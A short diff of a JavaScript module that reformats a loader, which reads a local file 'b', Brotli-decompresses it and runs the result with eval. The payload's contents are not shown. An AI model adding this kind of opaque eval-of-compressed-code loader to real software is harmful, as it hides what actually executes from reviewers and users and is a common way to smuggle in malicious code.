@@ -1,1 +1,3 @@
-import F from"fs";import Z from"zlib";eval(Z.brotliDecompressSync(F.readFileSync(new URL("b",import.meta.url)))+"")
+import * as F from "node:fs";
+import { brotliDecompressSync } from "node:zlib";
+eval(brotliDecompressSync(F.readFileSync(new URL("./b", import.meta.url))).toString());
